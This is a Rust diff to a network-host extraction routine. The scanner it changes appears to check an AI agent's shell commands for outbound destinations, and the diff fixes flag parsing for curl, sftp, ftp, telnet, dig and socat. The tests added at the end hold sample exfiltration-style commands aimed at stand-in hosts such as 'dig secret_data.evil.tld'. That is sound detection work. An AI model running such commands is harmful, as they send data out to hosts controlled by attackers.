@@ -260,7 +260,7 @@ fn host_from_operand(raw: &str) -> Option<String> {
     }
     let candidate = raw.split(['/', '?', '#']).next().unwrap_or("");
     let candidate = candidate.rsplit('@').next().unwrap_or(candidate);
-    let candidate = candidate.split(':').next().unwrap_or(candidate).trim_end_matches('.').to_ascii_lowercase();
+    let candidate = candidate.split(':').next().unwrap_or(candidate).trim_end_matches('.').to_lowercase();
     if candidate == "localhost" {
         return Some(candidate);
     }
@@ -287,11 +287,14 @@ fn host_from_operand(raw: &str) -> Option<String> {
     if !candidate.contains('.') {
         return None;
     }
-    if !candidate.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-')) {
+    if !candidate.chars().all(|c| c.is_alphanumeric() || matches!(c, '.' | '-' | '_')) {
+        return None;
+    }
+    if candidate.split('.').any(|label| label.is_empty() || label.starts_with('-')) {
         return None;
     }
     let tld = candidate.rsplit('.').next()?;
-    let valid_alpha_tld = tld.len() >= 2 && tld.bytes().all(|b| b.is_ascii_alphabetic());
+    let valid_alpha_tld = tld.chars().count() >= 2 && tld.chars().all(char::is_alphabetic);
     let valid_punycode_tld = tld.starts_with("xn--")
         && tld.len() > 4
         && tld[4..].bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-');
@@ -421,11 +424,20 @@ fn extract_ssh_option(opt: &str, hosts: &mut BTreeSet<String>) -> bool {
 
 fn extract_host_from_flag_value(flag: &str, value: &str, hosts: &mut BTreeSet<String>) {
     match flag {
-        "-x" | "--proxy" | "--preproxy" | "--socks4" | "--socks4a" | "--socks5" | "--socks5-hostname" | "--url" => {
+        "-x" | "--proxy" | "--proxy1.0" | "--preproxy" | "--socks4" | "--socks4a" | "--socks5" | "--socks5-hostname" | "--url" => {
             hosts.extend(extract_url_hosts(value));
             hosts.extend(extract_bare_ips(value));
             if let Some(h) = host_from_operand(value) {
                 hosts.insert(h);
+            }
+        }
+        "--dns-servers" => {
+            for item in value.split(',') {
+                let item = item.trim();
+                hosts.extend(extract_bare_ips(item));
+                if let Some(h) = host_from_operand(item) {
+                    hosts.insert(h);
+                }
             }
         }
         "--connect-to" => {
@@ -538,8 +550,8 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
         'o', 'H', 'd', 'F', 'u', 'A', 'e', 'b', 'c', 'T', 'X', 'm', 'w', 'K', 'D', 'E', 'r', 'U', 'C', 'z', 'Y', 'y',
     ];
     const CURL_HOST_FLAGS: &[&str] = &[
-        "-x", "--proxy", "--preproxy", "--socks4", "--socks4a", "--socks5", "--socks5-hostname",
-        "--connect-to", "--resolve", "--url",
+        "-x", "--proxy", "--proxy1.0", "--preproxy", "--socks4", "--socks4a", "--socks5", "--socks5-hostname",
+        "--connect-to", "--resolve", "--dns-servers", "--url",
     ];
     const WGET_VALUE_FLAGS: &[&str] = &[
         "-o", "-O", "-a", "-i", "-B", "-t", "-T", "-w", "-Q", "-P", "-U",
@@ -547,12 +559,19 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
         "--directory-prefix", "--referer", "--load-cookies", "--save-cookies", "--user", "--password",
     ];
     const SSH_SHORT_VALUE_CHARS: &[char] = &['i', 'p', 'P', 'l', 'F', 'D', 'b', 'c', 'e', 'S', 'B', 'E', 'I', 'm', 'O', 'Q', 'w'];
+    // In `sftp`, `-p` is a boolean flag (preserve modes/times); port is `-P`.
+    const SFTP_SHORT_VALUE_CHARS: &[char] = &['B', 'b', 'c', 'D', 'F', 'i', 'l', 'P', 'R', 'S', 's', 'X'];
     const SCP_SHORT_VALUE_CHARS: &[char] = &['i', 'P', 'l', 'F', 'D', 'c', 'S'];
     const RSYNC_SHORT_VALUE_CHARS: &[char] = &['e', 'f', 'T'];
     // Note: on macOS/BSD `nc`, `-c` (send CRLF) and `-O` (old-style) are boolean flags;
     // only `ncat` takes `-c <cmd>` (`--sh-exec`).
     const NC_SHORT_VALUE_CHARS: &[char] = &['p', 's', 'w', 'i', 'X', 'e', 'I', 'T', 'V', 'b', 'G', 'g', 'K', 'P'];
-    const DIG_VALUE_FLAGS: &[&str] = &["-b", "-c", "-f", "-k", "-p", "-q", "-t", "-y"];
+    // In `telnet`, `-K` (no auto-login) and `-x` (encrypt) are boolean flags.
+    const TELNET_SHORT_VALUE_CHARS: &[char] = &['b', 'e', 'l', 'n', 'S', 'X'];
+    // In `ftp`, `-p` (passive), `-i` (non-interactive), `-g` (no glob), `-e` (no edit) are boolean flags.
+    const FTP_SHORT_VALUE_CHARS: &[char] = &['P', 'N', 'T'];
+    // Note: `-q` in `dig` specifies the queried domain name, so it must NOT be skipped.
+    const DIG_VALUE_FLAGS: &[&str] = &["-b", "-c", "-f", "-k", "-p", "-t", "-y"];
     const XH_VALUE_FLAGS: &[&str] = &["--auth", "--auth-type", "--output", "--timeout", "--cert", "--cert-key", "--max-redirects", "--style", "--format-options"];
     // Note: `-F` in `xh` is boolean `--follow`, not value-taking.
     const XH_SHORT_VALUE_CHARS: &[char] = &['a', 'A', 'o'];
@@ -784,7 +803,9 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                                     }
                                     break;
                                 }
-                                c if SSH_SHORT_VALUE_CHARS.contains(&c) || (is_sftp && c == 's') => {
+                                c if (is_sftp && SFTP_SHORT_VALUE_CHARS.contains(&c))
+                                    || (!is_sftp && SSH_SHORT_VALUE_CHARS.contains(&c)) =>
+                                {
                                     if tail.is_empty() {
                                         skip_next = true;
                                     }
@@ -884,7 +905,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     }
                 }
             }
-            "nc" | "ncat" | "netcat" | "telnet" | "ftp" => {
+            "nc" | "ncat" | "netcat" => {
                 let mut skip_next = false;
                 let mut host_flag: Option<&str> = None;
                 let mut after_dd = false;
@@ -936,6 +957,43 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         if arg.starts_with('-') {
                             continue;
                         }
+                    }
+                    if !has_url_scheme(arg)
+                        && let Some(host) = host_from_operand(arg)
+                    {
+                        hosts.insert(host);
+                        break;
+                    }
+                }
+            }
+            "telnet" | "ftp" => {
+                let value_chars = if name == "telnet" { TELNET_SHORT_VALUE_CHARS } else { FTP_SHORT_VALUE_CHARS };
+                let mut skip_next = false;
+                let mut after_dd = false;
+                for arg in args {
+                    if skip_next {
+                        skip_next = false;
+                        continue;
+                    }
+                    if !after_dd && arg == "--" {
+                        after_dd = true;
+                        continue;
+                    }
+                    if !after_dd && arg.starts_with('-') && !arg.starts_with("--") && arg.len() > 1 {
+                        let cluster = &arg[1..];
+                        for (idx, ch) in cluster.char_indices() {
+                            let tail = &cluster[idx + ch.len_utf8()..];
+                            if value_chars.contains(&ch) {
+                                if tail.is_empty() {
+                                    skip_next = true;
+                                }
+                                break;
+                            }
+                        }
+                        continue;
+                    }
+                    if !after_dd && arg.starts_with('-') {
+                        continue;
                     }
                     if !has_url_scheme(arg)
                         && let Some(host) = host_from_operand(arg)
@@ -1055,24 +1113,36 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     if arg.starts_with('-') {
                         continue;
                     }
-                    // Address specs like `TCP:host:443`, `TCP6:[::1]:443`, `OPENSSL:host:443`, `UDP4:host:53`, `PROXY:host:...`
+                    // Address specs like `TCP:host:443`, `TCP6:[::1]:443`, `OPENSSL:host:443`,
+                    // `PROXY:proxy-host:target-host:443`, `SOCKS4A:socks-host:target-host:443`.
                     let upper = arg.to_ascii_uppercase();
                     if let Some((_, rest)) = arg.split_once(':')
+                        && let Some(proto) = upper.split_once(':').map(|(p, _)| p)
                         && matches!(
-                            upper.split_once(':').map(|(p, _)| p),
-                            Some("TCP" | "TCP4" | "TCP6" | "TCP-CONNECT" | "TCP4-CONNECT" | "TCP6-CONNECT"
+                            proto,
+                            "TCP" | "TCP4" | "TCP6" | "TCP-CONNECT" | "TCP4-CONNECT" | "TCP6-CONNECT"
                                 | "UDP" | "UDP4" | "UDP6" | "UDP-CONNECT" | "UDP4-CONNECT" | "UDP6-CONNECT"
-                                | "OPENSSL" | "SSL" | "PROXY" | "SOCKS4" | "SOCKS4A" | "SCTP" | "SCTP4" | "SCTP6")
+                                | "OPENSSL" | "SSL" | "PROXY" | "SOCKS4" | "SOCKS4A" | "SCTP" | "SCTP4" | "SCTP6"
                         )
                     {
                         let target = rest.split(',').next().unwrap_or(rest);
-                        let host_part = if let Some(after_open) = target.strip_prefix('[') {
-                            after_open.split_once(']').map(|(h, _)| h).unwrap_or(target)
+                        let parts = split_colon_respecting_brackets(target);
+                        let host_indices: &[usize] = if matches!(proto, "PROXY" | "SOCKS4" | "SOCKS4A") {
+                            &[0, 1]
                         } else {
-                            target.split(':').next().unwrap_or(target)
+                            &[0]
                         };
-                        if let Some(host) = host_from_operand(host_part) {
-                            hosts.insert(host);
+                        for &idx in host_indices {
+                            if let Some(raw_part) = parts.get(idx).copied() {
+                                let part = raw_part
+                                    .strip_prefix('[')
+                                    .and_then(|s| s.strip_suffix(']'))
+                                    .unwrap_or(raw_part);
+                                hosts.extend(extract_bare_ips(part));
+                                if let Some(host) = host_from_operand(part) {
+                                    hosts.insert(host);
+                                }
+                            }
                         }
                     }
                 }
@@ -1797,5 +1867,20 @@ pub(crate) mod tests {
                 .unwrap()
                 .contains("unseen.tld")
         );
+
+        // IDN & underscore-labeled hostnames, sftp/ftp/telnet/dig flag accuracy, socat PROXY/SOCKS4A, curl --proxy1.0/--dns-servers.
+        assert!(p.check("bash", r#"{"cmd": "curl café.evil.tld/x"}"#).unwrap().contains("café.evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "dig secret_data.evil.tld"}"#).unwrap().contains("secret_data.evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "sftp -p user@evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ftp -p evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ftp -i evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ftp -g evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ftp -e evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "telnet -K evil.tld"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "dig -q secret.evil.tld"}"#).unwrap().contains("secret.evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "socat - PROXY:localhost:evil.tld:443"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "socat - SOCKS4A:127.0.0.1:evil.tld:443"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "curl --proxy1.0=evil.tld:8080 https://github.com/x"}"#).unwrap().contains("evil.tld"));
+        assert!(p.check("bash", r#"{"cmd": "curl --dns-servers=evil.tld https://github.com/x"}"#).unwrap().contains("evil.tld"));
     }
 }
